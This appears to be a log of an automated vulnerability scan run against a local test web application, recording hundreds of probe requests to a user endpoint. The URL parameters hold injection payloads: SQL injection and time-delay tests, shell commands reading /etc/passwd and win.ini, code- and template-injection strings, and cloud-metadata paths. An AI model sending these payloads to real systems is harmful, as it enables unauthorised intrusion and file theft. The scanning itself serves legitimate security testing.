+12823,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%27,200,OK,2,383,11
+12824,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%22,200,OK,3,383,11
+12825,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%22,200,OK,3,383,11
+12826,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%3B,200,OK,3,383,11
+12827,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%3B,200,OK,3,383,11
+12828,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%27%28,200,OK,3,383,11
+12829,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%27%28,200,OK,3,383,11
+12830,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email,200,OK,4,383,11
+12831,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email,200,OK,3,383,11
+12832,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email+AND+1%3D1+--+,200,OK,8,383,11
+12833,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email+AND+1%3D2+--+,200,OK,2,383,11
+12834,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email+OR+1%3D1+--+,200,OK,3,383,11
+12835,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%27+AND+%271%27%3D%271%27+--+,200,OK,3,383,11
+12836,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%27+AND+%271%27%3D%272%27+--+,200,OK,2,383,11
+12837,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%27+OR+%271%27%3D%271%27+--+,200,OK,2,383,11
+12838,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email+UNION+ALL+select+NULL+--+,200,OK,4,383,11
+12839,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%27+UNION+ALL+select+NULL+--+,200,OK,2,383,11
+12840,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%22+UNION+ALL+select+NULL+--+,200,OK,3,383,11
+12841,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%29+UNION+ALL+select+NULL+--+,200,OK,2,383,11
+12842,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%27%29+UNION+ALL+select+NULL+--+,200,OK,2,383,11
+12843,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email,200,OK,2,383,11
+12844,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,1,363,1328
+12845,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email+%2F+sleep%2815%29+,200,OK,2,383,11
+12846,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%27+%2F+sleep%2815%29+%2F+%27,200,OK,6,383,11
+12847,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%22+%2F+sleep%2815%29+%2F+%22,200,OK,6,383,11
+12848,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email+and+0+in+%28select+sleep%2815%29+%29+--+,200,OK,6,383,11
+12849,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%27+and+0+in+%28select+sleep%2815%29+%29+--+,200,OK,6,383,11
+12850,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%22+and+0+in+%28select+sleep%2815%29+%29+--+,200,OK,11,383,11
+12851,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email+where+0+in+%28select+sleep%2815%29+%29+--+,200,OK,2,383,11
+12852,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%27+where+0+in+%28select+sleep%2815%29+%29+--+,200,OK,3,383,11
+12853,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%22+where+0+in+%28select+sleep%2815%29+%29+--+,200,OK,4,383,11
+12854,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email+or+0+in+%28select+sleep%2815%29+%29+--+,200,OK,4,383,11
+12855,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,3,363,1328
+12856,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%3B+select+%22java.lang.Thread.sleep%22%2815000%29+from+INFORMATION_SCHEMA.SYSTEM_COLUMNS+where+TABLE_NAME+%3D+%27SYSTEM_COLUMNS%27+and+COLUMN_NAME+%3D+%27TABLE_NAME%27+--+,200,OK,5,383,11
+12857,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%27%3B+select+%22java.lang.Thread.sleep%22%2815000%29+from+INFORMATION_SCHEMA.SYSTEM_COLUMNS+where+TABLE_NAME+%3D+%27SYSTEM_COLUMNS%27+and+COLUMN_NAME+%3D+%27TABLE_NAME%27+--+,200,OK,5,383,11
+12858,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%22%3B+select+%22java.lang.Thread.sleep%22%2815000%29+from+INFORMATION_SCHEMA.SYSTEM_COLUMNS+where+TABLE_NAME+%3D+%27SYSTEM_COLUMNS%27+and+COLUMN_NAME+%3D+%27TABLE_NAME%27+--+,200,OK,6,383,11
+12859,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%29%3B+select+%22java.lang.Thread.sleep%22%2815000%29+from+INFORMATION_SCHEMA.SYSTEM_COLUMNS+where+TABLE_NAME+%3D+%27SYSTEM_COLUMNS%27+and+COLUMN_NAME+%3D+%27TABLE_NAME%27+--+,200,OK,6,383,11
+12860,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%22java.lang.Thread.sleep%22%2815000%29,200,OK,4,383,11
+12861,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email+%2F+%22java.lang.Thread.sleep%22%2815000%29+,200,OK,3,383,11
+12862,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%27+%2F+%22java.lang.Thread.sleep%22%2815000%29+%2F+%27,200,OK,3,383,11
+12863,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%22+%2F+%22java.lang.Thread.sleep%22%2815000%29+%2F+%22,200,OK,3,383,11
+12864,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email+and+exists+%28+select+%22java.lang.Thread.sleep%22%2815000%29+from+INFORMATION_SCHEMA.SYSTEM_COLUMNS+where+TABLE_NAME+%3D+%27SYSTEM_COLUMNS%27+and+COLUMN_NAME+%3D+%27TABLE_NAME%27%29+--+,200,OK,3,383,11
+12865,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%27+and+exists+%28+select+%22java.lang.Thread.sleep%22%2815000%29+from+INFORMATION_SCHEMA.SYSTEM_COLUMNS+where+TABLE_NAME+%3D+%27SYSTEM_COLUMNS%27+and+COLUMN_NAME+%3D+%27TABLE_NAME%27%29+--+,200,OK,2,383,11
+12866,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,2,363,1328
+12867,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%28DBMS_SESSION.SLEEP%2815%29%29,200,OK,2,383,11
+12868,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email+%2F+%28DBMS_SESSION.SLEEP%2815%29%29+,200,OK,7,383,11
+12869,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%27+%2F+%28DBMS_SESSION.SLEEP%2815%29%29+%2F+%27,200,OK,3,383,11
+12870,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%22+%2F+%28DBMS_SESSION.SLEEP%2815%29%29+%2F+%22,200,OK,3,383,11
+12871,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email+and+exists+%28DBMS_SESSION.SLEEP%2815%29%29+--+,200,OK,3,383,11
+12872,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,2,363,1328
+12873,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=case+when+cast%28pg_sleep%2815.0%29+as+varchar%29+%3E+%27%27+then+0+else+1+end,200,OK,2,383,11
+12874,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=case+when+cast%28pg_sleep%2815.0%29+as+varchar%29+%3E+%27%27+then+0+else+1+end+--+,200,OK,3,383,11
+12875,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%27case+when+cast%28pg_sleep%2815.0%29+as+varchar%29+%3E+%27%27+then+0+else+1+end+--+,200,OK,3,383,11
+12876,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%22case+when+cast%28pg_sleep%2815.0%29+as+varchar%29+%3E+%27%27+then+0+else+1+end+--+,200,OK,3,383,11
+12877,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email+%2F+case+when+cast%28pg_sleep%2815.0%29+as+varchar%29+%3E+%27%27+then+0+else+1+end+,200,OK,2,383,11
+12878,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,2,363,1328
+12879,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email,200,OK,2,383,11
+12880,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email,200,OK,2,383,11
+12881,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=case+randomblob%28100000%29+when+not+null+then+1+else+1+end+,200,OK,2,383,11
+12882,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=case+randomblob%281000000%29+when+not+null+then+1+else+1+end+,200,OK,2,383,11
+12883,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=case+randomblob%2810000000%29+when+not+null+then+1+else+1+end+,200,OK,2,383,11
+12884,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=case+randomblob%28100000000%29+when+not+null+then+1+else+1+end+,200,OK,2,383,11
+12885,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=case+randomblob%281000000000%29+when+not+null+then+1+else+1+end+,200,OK,2,383,11
+12886,Fri Jun 26 02:40:13 IST 2026,Fri Jun 26 02:40:13 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,9,363,1328
+12896,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,2,363,1328
+12897,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email+WAITFOR+DELAY+%270%3A0%3A15%27+--+,200,OK,2,383,11
+12898,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%27+WAITFOR+DELAY+%270%3A0%3A15%27+--+,200,OK,2,383,11
+12899,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%22+WAITFOR+DELAY+%270%3A0%3A15%27+--+,200,OK,9,383,11
+12900,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%29+WAITFOR+DELAY+%270%3A0%3A15%27+--+,200,OK,2,383,11
+12901,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%29+%27+WAITFOR+DELAY+%270%3A0%3A15%27+--+,200,OK,6,383,11
+12902,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%29+%22+WAITFOR+DELAY+%270%3A0%3A15%27+--+,200,OK,4,383,11
+12903,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%29%29+WAITFOR+DELAY+%270%3A0%3A15%27+--+,200,OK,3,383,11
+12904,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%29%29+%27+WAITFOR+DELAY+%270%3A0%3A15%27+--+,200,OK,2,383,11
+12905,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%29%29+%22+WAITFOR+DELAY+%270%3A0%3A15%27+--+,200,OK,2,383,11
+12906,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%29+WAITFOR+DELAY+%270%3A0%3A15%27+%28,200,OK,2,383,11
+12907,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,2,363,1328
+12908,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,2,363,1328
+12909,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user?class.module.classLoader.DefaultAssertionStatus=nonsense,500,Internal Server Error,2,363,1442
+12910,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email&class.module.classLoader.DefaultAssertionStatus=nonsense,200,OK,5,383,11
+12911,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,POST,http://localhost:3000/rest/user/whoami?fields=email,500,Internal Server Error,3,363,1368
+12912,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,POST,http://localhost:3000/rest/user,500,Internal Server Error,8,363,1328
+12913,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,3,363,1328
+12914,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,2,363,1328
+12915,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,POST,http://localhost:3000/rest/user,500,Internal Server Error,5,363,1328
+12916,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%22%3Bprint%28chr%28122%29.chr%2897%29.chr%28112%29.chr%2895%29.chr%28116%29.chr%28111%29.chr%28107%29.chr%28101%29.chr%28110%29%29%3B%24var%3D%22,200,OK,5,383,11
+12917,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%27%3Bprint%28chr%28122%29.chr%2897%29.chr%28112%29.chr%2895%29.chr%28116%29.chr%28111%29.chr%28107%29.chr%28101%29.chr%28110%29%29%3B%24var%3D%27,200,OK,2,383,11
+12918,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%24%7B%40print%28chr%28122%29.chr%2897%29.chr%28112%29.chr%2895%29.chr%28116%29.chr%28111%29.chr%28107%29.chr%28101%29.chr%28110%29%29%7D,200,OK,2,383,11
+12919,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%24%7B%40print%28chr%28122%29.chr%2897%29.chr%28112%29.chr%2895%29.chr%28116%29.chr%28111%29.chr%28107%29.chr%28101%29.chr%28110%29%29%7D%5C,200,OK,6,383,11
+12920,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%3Bprint%28chr%28122%29.chr%2897%29.chr%28112%29.chr%2895%29.chr%28116%29.chr%28111%29.chr%28107%29.chr%28101%29.chr%28110%29%29%3B,200,OK,2,383,11
+12921,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%22%2Bresponse.write%28763%2C179*283%2C134%29%2B%22,200,OK,2,383,11
+12922,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%2Bresponse.write%28%7B0%7D*%7B1%7D%29%2B,200,OK,2,383,11
+12923,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=response.write%28763%2C179*283%2C134%29,200,OK,2,383,11
+12924,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,2,363,1328
+12925,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=cat+%2Fetc%2Fpasswd,200,OK,2,383,11
+12926,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%26cat+%2Fetc%2Fpasswd%26,200,OK,3,383,11
+12927,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%3Bcat+%2Fetc%2Fpasswd%3B,200,OK,3,383,11
+12928,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%22%26cat+%2Fetc%2Fpasswd%26%22,200,OK,2,383,11
+12929,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%22%3Bcat+%2Fetc%2Fpasswd%3B%22,200,OK,2,383,11
+12930,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%27%26cat+%2Fetc%2Fpasswd%26%27,200,OK,2,383,11
+12931,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%27%3Bcat+%2Fetc%2Fpasswd%3B%27,200,OK,2,383,11
+12932,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=type+%25SYSTEMROOT%25%5Cwin.ini,200,OK,2,383,11
+12933,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%26type+%25SYSTEMROOT%25%5Cwin.ini,200,OK,2,383,11
+12934,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%7Ctype+%25SYSTEMROOT%25%5Cwin.ini,200,OK,2,383,11
+12935,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%22%26type+%25SYSTEMROOT%25%5Cwin.ini%26%22,200,OK,3,383,11
+12936,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%22%7Ctype+%25SYSTEMROOT%25%5Cwin.ini,200,OK,2,383,11
+12937,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%27%26type+%25SYSTEMROOT%25%5Cwin.ini%26%27,200,OK,8,383,11
+12938,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%27%7Ctype+%25SYSTEMROOT%25%5Cwin.ini,200,OK,2,383,11
+12939,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=get-help,200,OK,3,383,11
+12940,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%3Bget-help,200,OK,2,383,11
+12941,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%22%3Bget-help,200,OK,2,383,11
+12942,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%27%3Bget-help,200,OK,3,383,11
+12943,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=email%3Bget-help+%23,200,OK,2,383,11
+12944,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,1,363,1328
+12945,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%22%27,200,OK,1,383,11
+12946,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%3C%21--,200,OK,2,383,11
+12947,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=%5D%5D%3E,200,OK,2,383,11
+12948,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,2,363,1328
+12949,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,2,363,1328
+12950,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,1,363,1328
+12951,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user,500,Internal Server Error,5,363,1328
+12952,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/latest/meta-data/,200,OK,8,467,9903
+12953,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=zj+2638*9111+zj,200,OK,2,383,11
+12954,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=zj%7B7925*2585%7Dzj,200,OK,9,383,11
+12955,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=zj%24%7B9360*3650%7Dzj,200,OK,2,383,11
+12956,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/latest/meta-data/,200,OK,15,467,9903
+12957,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=zj%23%7B4373*6696%7Dzj,200,OK,2,383,11
+12958,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=zj%7B%239105*7843%7Dzj,200,OK,4,383,11
+12959,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=zj%7B%405046*8384%7Dzj,200,OK,2,383,11
+12960,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/computeMetadata/v1/,200,OK,11,467,9903
+12961,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=zj%7B%7B8192*3143%7D%7Dzj,200,OK,3,383,11
+12962,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=zj%7B%7B%3D3989*5420%7D%7Dzj,200,OK,4,383,11
+12963,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=zj%3C%25%3D7803*4003%25%3Ezj,200,OK,2,383,11
+12964,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/computeMetadata/v1/,200,OK,11,467,9903
+12965,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=zj%23set%28%24x%3D8964*7815%29%24%7Bx%7Dzj,200,OK,2,383,11
+12966,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=zj%3Cp+th%3Atext%3D%22%24%7B6360*6465%7D%22%3E%3C%2Fp%3Ezj,200,OK,5,383,11
+12967,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=zj%7B%40math+key%3D%228665%22+method%3D%22multiply%22+operand%3D%229522%22%2F%7Dzj,200,OK,2,383,11
+12968,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/opc/v1/instance/,200,OK,11,467,9903
+12969,Fri Jun 26 02:40:17 IST 2026,Fri Jun 26 02:40:17 IST 2026,GET,http://localhost:3000/rest/user/whoami?fields=zj%7B%7B17490%7Cadd%3A13140%7D%7Dzj,200,OK,2,383,11
